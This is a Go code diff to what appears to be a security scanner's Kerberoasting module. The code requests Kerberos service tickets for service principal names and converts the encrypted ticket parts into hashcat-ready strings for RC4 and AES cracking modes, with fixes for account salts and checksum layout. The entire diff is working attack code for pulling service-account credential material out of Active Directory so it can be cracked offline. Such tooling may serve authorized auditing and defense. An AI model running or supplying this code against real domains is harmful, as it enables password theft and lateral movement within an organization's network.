@@ -17,6 +17,14 @@ import (
 	"github.com/jcmturner/gokrb5/v8/credentials"
 )
 
+// Target is one SPN to roast and the sAMAccountName of the account that owns it. The KDC never
+// says whose key encrypted a ticket, and an AES key is salted with that account's name, so an AES
+// hash without it cannot be cracked.
+type Target struct {
+	SPN     string
+	Account string
+}
+
 // Hash is one successfully extracted, still-encrypted service ticket.
 type Hash struct {
 	SAMAccountName string
@@ -31,9 +39,9 @@ type Failure struct {
 	Err error
 }
 
-// Roast requests a service ticket for each SPN using the scan's own credentials and
+// Roast requests a service ticket for each target using the scan's own credentials and
 // extracts the encrypted part. It does not stop on a single SPN's failure.
-func Roast(cfg *model.ScanConfig, spns []string) ([]Hash, []Failure) {
+func Roast(cfg *model.ScanConfig, targets []Target) ([]Hash, []Failure) {
 	server := cfg.Server
 	if server == "" {
 		server = cfg.Domain
@@ -69,38 +77,52 @@ func Roast(cfg *model.ScanConfig, spns []string) ([]Hash, []Failure) {
 
 	var hashes []Hash
 	var fails []Failure
-	for _, spn := range spns {
-		tkt, _, err := cl.GetServiceTicket(spn)
+	for _, t := range targets {
+		tkt, _, err := cl.GetServiceTicket(t.SPN)
 		if err != nil {
-			fails = append(fails, Failure{SPN: spn, Err: err})
+			fails = append(fails, Failure{SPN: t.SPN, Err: err})
 			continue
 		}
-		h, err := hashcatFormat(cl.Credentials.UserName(), cl.Credentials.Domain(), spn, tkt.EncPart.EType, tkt.EncPart.Cipher)
+		h, err := hashcatFormat(t.Account, tkt.Realm, t.SPN, tkt.EncPart.EType, tkt.EncPart.Cipher)
 		if err != nil {
-			fails = append(fails, Failure{SPN: spn, Err: err})
+			fails = append(fails, Failure{SPN: t.SPN, Err: err})
 			continue
 		}
-		hashes = append(hashes, Hash{SAMAccountName: cl.Credentials.UserName(), SPN: spn, EType: tkt.EncPart.EType, Hashcat: h})
+		hashes = append(hashes, Hash{SAMAccountName: t.Account, SPN: t.SPN, EType: tkt.EncPart.EType, Hashcat: h})
 	}
 	return hashes, fails
 }
 
+// aesChecksumLen is the truncated HMAC-SHA1-96 that ends an RFC 3962 (AES) ciphertext.
+const aesChecksumLen = 12
+
 // hashcatFormat matches hashcat modes 13100 (RC4, etype 23), 19600 (AES128, etype 17) and
-// 19700 (AES256, etype 18) for a TGS-REP. For RC4, RFC 4757's wire layout is a 16-byte
-// HMAC-MD5 checksum followed by the encrypted data, which is exactly the split hashcat's
-// legacy "$krb5tgs$23$*...*$checksum$edata2" format expects. AES tickets carry their own
-// trailing integrity tag already appended on the wire, so the full ciphertext is used as-is.
-func hashcatFormat(user, realm, spn string, et int32, cipher []byte) (string, error) {
+// 19700 (AES256, etype 18) for a TGS-REP. account is the service account that owns the SPN, not
+// the user who asked for the ticket.
+//
+// RC4 (RFC 4757) puts a 16-byte checksum before the encrypted data; AES puts a 12-byte one after
+// it. hashcat wants the checksum first in both. It also builds the AES key salt from the realm
+// and account fields, so AES needs the real account name; for RC4 the name is only a label.
+func hashcatFormat(account, realm, spn string, et int32, cipher []byte) (string, error) {
+	spn = strings.ReplaceAll(spn, ":", "~") // ':' separates hash and password in cracker output
 	switch et {
 	case 23:
 		if len(cipher) < 17 {
 			return "", fmt.Errorf("RC4 ciphertext too short (%d bytes)", len(cipher))
 		}
-		return fmt.Sprintf("$krb5tgs$23$*%s$%s$%s*$%s$%s", user, realm, spn, hex.EncodeToString(cipher[:16]), hex.EncodeToString(cipher[16:])), nil
-	case 17:
-		return fmt.Sprintf("$krb5tgs$17$%s$%s$%s$%s", user, realm, spn, hex.EncodeToString(cipher)), nil
-	case 18:
-		return fmt.Sprintf("$krb5tgs$18$%s$%s$%s$%s", user, realm, spn, hex.EncodeToString(cipher)), nil
+		if account == "" {
+			account = "unknown"
+		}
+		return fmt.Sprintf("$krb5tgs$23$*%s$%s$%s*$%s$%s", account, realm, spn, hex.EncodeToString(cipher[:16]), hex.EncodeToString(cipher[16:])), nil
+	case 17, 18:
+		if account == "" {
+			return "", fmt.Errorf("the ticket uses AES, whose key is salted with the service account's name: pass --account <sAMAccountName>, or use --scan-id")
+		}
+		n := len(cipher) - aesChecksumLen
+		if n < 1 {
+			return "", fmt.Errorf("AES ciphertext too short (%d bytes)", len(cipher))
+		}
+		return fmt.Sprintf("$krb5tgs$%d$%s$%s$*%s*$%s$%s", et, account, realm, spn, hex.EncodeToString(cipher[n:]), hex.EncodeToString(cipher[:n])), nil
 	default:
 		return "", fmt.Errorf("unsupported ticket encryption type %d (expected RC4-HMAC 23, AES128 17, or AES256 18)", et)
 	}
